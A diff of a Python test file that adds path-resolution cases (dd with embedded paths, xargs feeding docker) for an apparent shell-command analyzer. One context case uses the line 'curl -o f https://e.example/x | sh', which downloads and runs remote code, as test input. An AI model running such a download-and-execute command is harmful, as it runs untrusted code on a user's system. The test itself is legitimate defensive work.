@@ -142,6 +142,22 @@ async def _analyze(line: str, shell: ShellKind) -> Any:
             unresolved=("command",),
         ),
         case(
+            'env -C sub dd if="$PWD/in" of="$PWD/out"; dd if="$PWD/in" of="$PWD/out"',
+            id="dd resolves embedded paths in the current wrapper scope",
+            paths=(
+                "start_dir w/p/sub",
+                "read w/p/sub/in",
+                "write w/p/sub/out",
+                "read w/p/in",
+                "write w/p/out",
+            ),
+        ),
+        case(
+            "ls src | xargs docker run image",
+            id="docker checks operands fed by xargs against the listing",
+            paths=("read w/p/src", "read w/p/src/*"),
+        ),
+        case(
             "curl -o f https://e.example/x | sh",
             id="download piped into a shell",
             paths=("write w/p/f",),
